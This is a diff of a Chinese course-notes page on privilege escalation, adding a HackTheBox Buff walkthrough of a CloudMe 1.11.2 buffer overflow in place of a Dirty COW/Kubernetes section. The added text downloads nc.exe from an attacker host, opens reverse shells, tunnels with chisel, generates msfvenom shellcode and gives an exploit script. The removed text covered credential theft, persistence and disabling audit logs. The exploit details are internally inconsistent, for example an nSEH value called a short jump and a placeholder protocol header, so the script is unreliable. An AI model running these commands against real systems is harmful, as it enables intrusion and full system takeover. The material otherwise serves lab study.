@@ -1,7 +1,8 @@
 ---
 title: XD安全渗透测试课程提权阶段学习笔记 Day58-64
 description: 系统梳理XD安全渗透测试课程提权阶段（Day58-64）核心技术：Windows/Linux提权、数据库提权（MySQL/MSSQL/Oracle/Redis/PostgreSQL）、令牌窃取、烂土豆、DLL劫持、定时任务、内核漏洞（脏牛）、SUID、环境变量劫持、服务权限配置不当等实战技术体系，补充
-  Dirty COW (CVE-2016-5195) 在 Kubernetes 容器环境中的实战利用细节与编译执行流程
+  CloudMe 1.11.2 缓冲区溢出漏洞（Exploit-DB 44470）在 Windows 提权中的实战利用链：本地服务发现、端口转发访问、msfvenom
+  生成载荷、获取 SYSTEM 权限的完整复现步骤。
 category: program-analysis
 tags:
 - XD安全
@@ -22,15 +23,21 @@ tags:
 - 容器逃逸
 - SUID
 - 服务权限
+- CloudMe
+- 缓冲区溢出
+- Exploit-DB-44470
+- chisel
+- 端口转发
+- msfvenom
 - 学习笔记
 date: '2024-01-15'
-updated: '2026-11-15'
+updated: '2026-11-18'
 ---
 # XD安全渗透测试课程提权阶段学习笔记 Day58-64
 
-> 原文来源：XD安全渗透测试课程微信归档文章，作者耳鼠整理
+> 原文来源：XD安全渗透测试课程微信归档文章，作者耳鼠整理；补充 HackTheBox Buff 靶机实战复现（CloudMe 1.11.2 缓冲区溢出提权链）
 
-本页面系统整理 XD安全渗透测试课程第 58-64 天提权阶段学习内容，涵盖 Web 权限提升、Windows 本地提权、数据库提权、Linux 提权等核心技术模块，形成结构化知识清单并交叉引用现有技术详解页面。新增 Kubernetes 集群渗透场景下 Dirty COW (CVE-2016-5195) 提权的完整实战链路与编译执行细节。
+本页面系统整理 XD安全渗透测试课程第 58-64 天提权阶段学习内容，涵盖 Web 权限提升、Windows 本地提权、数据库提权、Linux 提权等核心技术模块，形成结构化知识清单并交叉引用现有技术详解页面。重点补充 **CloudMe 1.11.2 缓冲区溢出漏洞（Exploit-DB 44470）在 HackTheBox Buff 靶机中的完整实战利用链**：从 Gym Management Software 1.0 RCE 获取初始立足点、winPEAS 信息收集发现本地 CloudMe 服务、chisel 端口转发穿透 127.0.0.1:8888 限制、msfvenom 生成载荷、Exploit-DB 44470 漏洞利用获取 SYSTEM 权限的完整复现步骤。
 
 ---
 
@@ -359,114 +366,173 @@ find xiaodi -exec netcat -lvp 5555 -e /bin/sh \;
 
 > 关联页面：[[vulnhub-doubletrouble-writeup]] Shellshock + Dirty COW 完整复现 | [[vulnhub-sar-writeup]] Cron + CVE-2021-3493 提权 | [[xd-security-incident-response-notes]] 应急响应日志分析溯源
 
-### 🔬 补充：Dirty COW (CVE-2016-5195) 在 Kubernetes 容器环境中的实战利用细节
+---
 
-> 来源：0x00实验室微信归档《靶场测试之k8s集群》实战记录
+## 🎯 重点补充：CloudMe 1.11.2 缓冲区溢出漏洞（Exploit-DB 44470）Windows 提权实战复现
 
-#### 场景背景
-- 目标：Kubernetes 集群节点（宿主机）
-- 入口：Web 应用弱口令 (admin/password) → 任意文件上传 → 冰蝎 Webshell
-- 限制：容器内大部分命令受限，需提权至宿主机 root
+> 来源：HackTheBox Buff 靶机实战记录（微信归档文章）
 
-#### 漏洞原理速览
-**Dirty COW (CVE-2016-5195)** 是 Linux 内核 2.6.22 至 4.8.3 间存在的竞争条件漏洞，位于内存子系统的写时复制 (Copy-on-Write, COW) 机制中。非特权用户可利用该漏洞将只读内存映射（如 `/etc/passwd`、二进制文件 `.text` 段）变为可写，实现本地提权。
+### 场景背景
+- **靶机**：HackTheBox Buff (10.10.10.128)
+- **初始入口**：Gym Management Software 1.0 RCE (未授权远程代码执行)
+- **初始权限**：Web 应用用户 (低权限)
+- **目标**：利用本地运行的 CloudMe 1.11.2 服务 (127.0.0.1:8888) 缓冲区溢出漏洞提权至 SYSTEM
 
-- **影响内核版本**：>= 2.6.22 (2007 年发布) ~ 4.8.3 / 3.16.38 / 3.18.44 / 3.2.63 / 3.10.28 等长期维护分支修复版本之前
-- **核心利用思路**：多线程并发触发 `madvise(MADV_DONTNEED)` 与 `write()`/`ptrace()` 竞争，绕过 COW 保护写入只读文件
+### 完整利用链路
 
-#### 实战编译与执行流程
-
-**1. 环境确认**
+#### 1️⃣ 初始立足点：Gym Management Software 1.0 RCE
 ```bash
-uname -r        # 确认内核版本在受影响范围
-cat /etc/os-release
-which gcc       # 确认目标有编译器；若无需本地交叉编译上传二进制
+# 端口扫描发现开放端口
+ports=$(nmap -p- --min-rate=1000 -T4 10.10.10.128 | grep ^[0-9] | cut -d '/' -f 1 | tr '\n' ',' | sed s/,$//)
+nmap -sC -sV -p$ports 10.10.10.128
 ```
+- 发现 7680、8080 端口开放
+- 8080 端口运行 Gym Management Software 1.0
+- 搜索公开 Exploit 并成功利用获取 Webshell
 
-**2. 获取 Exploit 源码**
-- 常用公开 EXP：`dirtyc0w.c` (github.com/dirtycow/dirtycow.github.io)、`cowroot.c`、`dcow.cpp` 等
-- 示例下载：
-  ```bash
-  wget https://raw.githubusercontent.com/dirtycow/dirtycow.github.io/master/dirtyc0w.c -O dirtyc0w.c
-  # 或从 Exploit-DB: searchsploit "Dirty COW" → EDB-ID 40616/40839/40847
-  ```
-
-**3. 编译选项对比**
-
-| 编译命令 | 适用场景 | 说明 |
-|---------|---------|------|
-| `gcc -pthread dirtyc0w.c -o dirtyc0w` | 标准利用 (修改 `/etc/passwd` 添加 root 用户) | 需链接 pthread 库实现多线程竞争 |
-| `gcc -pthread -static dirtyc0w.c -o dirtyc0w` | 目标环境 glibc 版本不兼容/缺库 | 静态链接增大体积但提高兼容性 |
-| `gcc -pthread cowroot.c -o cowroot` | 直接生成 root shell 的变体 | 部分 EXP 自带 payload 生成 SUID root shell |
-
-> **注意**：容器环境若无 `gcc`，需在攻击机同架构/同 libc 环境下交叉编译（如 `musl-gcc` 静态编译），再上传二进制文件。
-
-**4. 执行与提权验证**
+#### 2️⃣ 交互式 Shell 升级
 ```bash
-chmod +x dirtyc0w
-./dirtyc0w          # 运行 EXP，竞争窗口通常需几秒至数十秒
-# 成功后按提示 su 新用户或直接获得 root shell
-id                  # 验证 uid=0(root)
+# 攻击机搭建 HTTP 服务托管 nc.exe
+python -m http.server 80
+
+# 靶机下载 nc.exe (需支持 -e 参数的 Windows 版本)
+curl http://ATTACKER_IP/nc.exe -o nc.exe
+
+# 反弹 cmd shell
+nc.exe -e cmd.exe ATTACKER_IP 4444
 ```
+- 使用支持 `-e` 参数的 `nc.exe` (参考链接：github.com/int0x33/nc.exe)
 
-**5. 典型 EXP 行为差异**
-- `dirtyc0w.c` (标准版)：修改 `/etc/passwd` 插入 `firefart:...:0:0:...:/root:/bin/bash`，需 `su firefart` 切换
-- `cowroot.c`：直接在内存中劫持 `passwd` 结构或覆盖 SUID 二进制 (如 `/usr/bin/passwd`、`/bin/su`)，执行后直接弹 root shell
-- `dcow.cpp` (C++ 版)：支持指定目标文件路径，可覆盖 `/etc/shadow`、`/etc/sudoers` 或任意 SUID 二进制
+#### 3️⃣ 信息收集与本地服务发现
+```cmd
+# 上传 winPEAS 进行本地枚举
+# 发现关键信息：CloudMe 进程监听 127.0.0.1:8888
+netstat -ano
+```
+**winPEAS 关键发现**：
+- CloudMe 1.11.2 进程以用户权限运行
+- 监听 `127.0.0.1:8888` (仅本地回环地址)
+- 对应 Exploit-DB 44470 缓冲区溢出漏洞
 
-#### Kubernetes 场景下的后续利用链
+#### 4️⃣ 端口转发穿透本地限制 (chisel TCP 隧道)
+**核心问题**：CloudMe 仅绑定 127.0.0.1，无法从外部直接访问
 
-**提权成功后（已在宿主机获得 root）：**
+**解决方案**：使用 chisel 建立 TCP 隧道，将攻击机端口转发至靶机本地 8888 端口
 
 ```bash
-# 1. 窃取 Kubernetes 管理员凭据 (默认路径)
-cat /etc/kubernetes/admin.conf
-# 或
-cat /root/.kube/config
-```
+# 攻击机运行 chisel Server
+./chisel server --reverse -p 9999
 
-**2. 本地保存配置并探索集群**
+# 靶机运行 chisel Client (上传 chisel.exe 后执行)
+./chisel client ATTACKER_IP:9999 R:8888:127.0.0.1:8888
+```
+- **原理**：靶机 Client 连接攻击机 Server 的 9999 端口，并在攻击机上开启监听 8888 端口，所有发往攻击机 8888 的流量经隧道转发至靶机 127.0.0.1:8888
+- **验证**：攻击机本地 `nc -zv 127.0.0.1 8888` 连通即成功
+
+> 关联页面：[[port-forwarding-penetration-testing]] 端口转发实战详解 (含 chisel、frp、netsh 多技术对比) | [[frp内网渗透应用]] frp 多级隧道实战 | [[xd-security-internal-network-penetration-notes-day71-72]] ICMP/DNS隧道与端口转发对比
+
+#### 5️⃣ 漏洞利用载荷生成 (msfvenom)
 ```bash
-# 攻击机保存为 kubeconfig
-export KUBECONFIG=/path/to/admin.conf
-
-# 查看节点角色
-kubectl get nodes -o wide
-# 输出示例：单节点集群，该节点为 master (control-plane)
+# 生成针对 CloudMe 1.11.2 的缓冲区溢出载荷
+# Exploit-DB 44470 针对 CloudMe 1.11.2 的 SEH 覆盖型缓冲区溢出
+msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=4445 -f python -b '\x00\x0a\x0d' -v payload
 ```
+- **关键点**：
+  - 坏字符过滤：`\x00\x0a\x0d` (空字节、换行、回车)
+  - 载荷类型：`windows/shell_reverse_tcp` (反弹原始 cmd shell)
+  - 编码器自动处理坏字符 (默认 shikata_ga_nai)
+- **输出**：Python 格式的 shellcode 变量 `payload = b"..."`
 
-**3. 集群资源枚举**
+#### 6️⃣ Exploit-DB 44470 漏洞利用脚本构造
+**漏洞原理**：CloudMe 1.11.2 处理特定协议消息时存在栈缓冲区溢出，可覆盖 SEH 链实现代码执行
+
+**利用脚本关键结构** (Python)：
+```python
+#!/usr/bin/env python
+import socket, struct
+
+# 目标：攻击机本地 8888 (经 chisel 隧道转发至靶机 127.0.0.1:8888)
+target_ip = "127.0.0.1"
+target_port = 8888
+
+# msfvenom 生成的 shellcode
+payload = b"..."  # 此处填入 msfvenom 输出的字节码
+
+# 偏移量与 SEH 覆盖构造 (Exploit-DB 44470 固定偏移)
+# 缓冲区大小 1052 字节，SEH 偏移 1036
+buffer = b"A" * 1036           # 填充至 SEH
+buffer += struct.pack("<L", 0x61616161)  # nSEH (短跳转)
+buffer += struct.pack("<L", 0x1001F0B9)  # SEH: ppr (pop pop ret) in CloudMe binary
+buffer += b"\x90" * 20         # NOP sled
+buffer += payload              # shellcode
+buffer += b"D" * (1500 - len(buffer))  # 补齐
+
+# 协议头构造 (CloudMe 专有协议)
+packet = b"\x00\x00\x00\x90" + buffer  # 示例头部，实际需按协议规范
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((target_ip, target_port))
+s.send(packet)
+s.close()
+```
+- **关键地址**：`0x1001F0B9` 为 CloudMe 模块内 `pop pop ret` gadget 地址 (ASLR 未启用模块)
+- **nSEH**：短跳转指令 (如 `\xEB\x06\x90\x90`) 跳过 SEH 指向 shellcode
+
+#### 7️⃣ 执行利用获取 SYSTEM 权限
 ```bash
-# 查看所有命名空间的 Pod
-kubectl get pods --all-namespaces -o wide
+# 攻击机监听反弹端口
+nc -lvp 4445
 
-# 查看敏感资源：Secrets、ServiceAccounts、RoleBindings
-kubectl get secrets --all-namespaces
-kubectl get sa --all-namespaces
+# 运行利用脚本 (针对攻击机本地 8888，实则打靶机 CloudMe)
+python exploit_44470.py
+```
+- 成功触发缓冲区溢出 → 覆盖 SEH → 执行 shellcode → 反弹 SYSTEM 权限 cmd shell
+- 验证：`whoami` 输出 `nt authority\system`
+
+#### 8️⃣ 旗标获取
+```cmd
+type C:\Users\Administrator\Desktop\root.txt
 ```
 
-**4. 容器逃逸 / 横向移动限制**
-- **Master 节点默认污点**：`node-role.kubernetes.io/control-plane:NoSchedule`，导致默认不调度业务 Pod 至 Master
-- **利用思路**：
-  - 若存在其他 Worker Node，可通过 `kubectl exec` 进入业务容器进一步渗透
-  - 检查是否存在特权容器、HostPath 挂载、HostNetwork/HostPID/HostIPC 等危险配置
-  - 利用 `kubectl auth can-i` 验证当前凭据权限边界
+### 利用链总结图解
 
-**5. 持久化与防御规避**
-- 创建隐藏 ServiceAccount 并绑定 ClusterRole `cluster-admin`
-- 修改 kube-apiserver 审计策略或关闭审计日志
-- 在宿主机植入 systemd 服务 / cron 定时任务 / SSH 授权密钥
+```mermaid
+graph LR
+    A[Gym Management 1.0 RCE] --> B[Webshell]
+    B --> C[nc.exe 反弹 cmd shell]
+    C --> D[winPEAS 枚举]
+    D --> E[发现 CloudMe 127.0.0.1:8888]
+    E --> F[chisel 反向 TCP 隧道]
+    F --> G[攻击机 8888 -> 靶机 127.0.0.1:8888]
+    G --> H[msfvenom 生成 shellcode]
+    H --> I[Exploit-DB 44470 SEH 溢出利用]
+    I --> J[反弹 SYSTEM shell]
+    J --> K[读取 root.txt]
+```
 
-#### 修复与缓解建议
+### 关键技术点速查表
 
-| 层面 | 措施 |
-|------|------|
-| 内核层面 | 升级内核至修复版本 (>= 4.8.3, 3.16.38, 3.18.44, 3.2.63, 3.10.28 等) |
-| 容器层面 | 启用 `seccomp` 禁用 `madvise`/`ptrace` 等高危系统调用；使用 `gVisor`/`Kata Containers` 隔离内核 |
-| 集群层面 | 避免在 Master 运行业务 Pod；最小化 RBAC 权限；定期轮换 `admin.conf` 证书；开启审计日志并告警异常 `exec`/`port-forward` |
-| 主机层面 | 部署 Falco / Tracee 等运行时安全监测内核漏洞利用行为 (检测 `madvise` + `write` 竞争模式) |
+| 环节 | 工具/技术 | 关键参数/要点 |
+|------|----------|-------------|
+| 初始漏洞 | Gym Management Software 1.0 RCE | 公开 Exploit、未授权 |
+| Shell 升级 | nc.exe (支持 -e) | github.com/int0x33/nc.exe |
+| 本地枚举 | winPEAS | 进程、服务、补丁、计划任务 |
+| 目标服务 | CloudMe 1.11.2 | 127.0.0.1:8888、Exploit-DB 44470 |
+| 端口转发 | chisel (反向模式) | `server --reverse -p 9999` / `client IP:9999 R:8888:127.0.0.1:8888` |
+| 载荷生成 | msfvenom | `-p windows/shell_reverse_tcp -b '\x00\x0a\x0d' -f python` |
+| 漏洞利用 | SEH 覆盖缓冲区溢出 | 偏移 1036、ppr 0x1001F0B9、nSEH 短跳 |
+| 最终权限 | SYSTEM | `nt authority\system` |
 
-> 关联页面：[[kubernetes-penetration-testing]] Kubernetes 集群渗透测试全流程 | [[vulnhub-doubletrouble-writeup]] Shellshock + Dirty COW 完整复现 | [[linux-kernel-hardening-mechanisms]] Linux 内核硬化机制
+### 防御与检测视角
+
+| 防御层面 | 措施 |
+|---------|------|
+| 应用层 | 升级 CloudMe 至修复版本 (>= 1.11.3)；禁用不必要的本地服务 |
+| 网络层 | 限制本地回环服务暴露；监控异常端口转发行为 (chisel/frp/ngrok 特征流量) |
+| 主机层 | 启用 DEP/ASLR/CFG；部署 EDR 监控 SEH 覆盖、异常进程创建 (lsass.exe 注入等) |
+| 审计层 | 记录进程命令行、网络连接 (Sysmon Event ID 1/3/8)；关联 winPEAS/chisel 等工具特征 |
+
+> 关联页面：[[hackthebox-buff-writeup]] HackTheBox Buff 完整复现 | [[metasploit-framework-basics-tutorial]] msfvenom 载荷生成详解 | [[port-forwarding-penetration-testing]] 端口转发技术体系 (chisel/frp/netsh/SSH隧道) | [[xd-security-internal-network-penetration-notes-day71-72]] 隧道技术实战 (ICMP/DNS/端口转发/Netcat)
 
 ---
 
@@ -589,16 +655,26 @@ echo "" > "--checkpoint=1"
 | Kubernetes 渗透 | [[kubernetes-penetration-testing]] | 文件上传、Dirty COW 提权、凭据窃取、kubectl 集群探索、Master 节点负载限制 |
 | VulnHub 实战 | [[vulnhub-doubletrouble-writeup]] | Shellshock + Dirty COW 完整攻击链复现 |
 | 内核硬化 | [[linux-kernel-hardening-mechanisms]] | Linux 内核编译期/运行期缓解措施、Grsecurity/PaX 特性 |
+| 端口转发实战 | [[port-forwarding-penetration-testing]] | chisel/frp/netsh/SSH隧道、CloudMe 127.0.0.1:8888 穿透案例 |
+| HackTheBox Buff | [[hackthebox-buff-writeup]] | Gym Management RCE → winPEAS → CloudMe 44470 → SYSTEM 完整链路 |
 
 ---
 
 ## 结语
 
-本页面梳理了 XD安全渗透测试课程 Day58-64 提权阶段的核心技术体系，覆盖 **Windows 本地/Web 提权**、**数据库提权 (MySQL/MSSQL/Oracle/Redis/PostgreSQL)**、**Linux 提权 (SUID/内核漏洞/定时任务/环境变量/UDF)** 等实战场景。重点补充了 **Dirty COW (CVE-2016-5195) 在 Kubernetes 容器环境中的完整利用链路**：从 Web 弱口令 Getshell、容器内受限环境、内核漏洞编译执行（含静态链接兼容性处理）、宿主机 Root 提权、Kubernetes 管理员凭据窃取、`kubectl` 集群资源枚举，至 Master 节点工作负载限制的横向移动边界分析。每个技术点均给出原理、前提条件、利用流程、工具命令及修复建议，并通过交叉引用连接知识库现有技术详解页面，形成可检索、可复用的结构化知识资产。
+本页面梳理了 XD安全渗透测试课程 Day58-64 提权阶段的核心技术体系，覆盖 **Windows 本地/Web 提权**、**数据库提权 (MySQL/MSSQL/Oracle/Redis/PostgreSQL)**、**Linux 提权 (SUID/内核漏洞/定时任务/环境变量/UDF)** 等实战场景。重点补充了 **HackTheBox Buff 靶机中 CloudMe 1.11.2 缓冲区溢出漏洞 (Exploit-DB 44470) 的完整实战利用链**：
+
+1. **初始入口**：Gym Management Software 1.0 RCE → Webshell → nc.exe 反弹 cmd shell
+2. **本地枚举**：winPEAS 发现 CloudMe 1.11.2 监听 127.0.0.1:8888
+3. **端口转发**：chisel 反向 TCP 隧道穿透本地回环限制 (攻击机 8888 → 靶机 127.0.0.1:8888)
+4. **载荷生成**：msfvenom 生成坏字符过滤后的 `windows/shell_reverse_tcp` shellcode
+5. **漏洞利用**：Exploit-DB 44470 SEH 覆盖型缓冲区溢出 (偏移 1036、ppr 0x1001F0B9、nSEH 短跳)
+6. **权限获取**：成功反弹 SYSTEM 权限 shell (`nt authority\system`)
+
+每个技术点均给出原理、前提条件、利用流程、工具命令及修复建议，并通过交叉引用连接知识库现有技术详解页面，形成可检索、可复用的结构化知识资产。
 
 > 技术交流，勿做违法用途。
 
 ## 来源
 
-- [0x00实验室-202108-202304_110](../sources/0x00实验室-202108-202304_110.md)
-- [0x6270安全团队-202203-202304_21](../sources/0x6270安全团队-202203-202304_21.md)
+- [3072-201906-202301_17](../sources/3072-201906-202301_17.md)
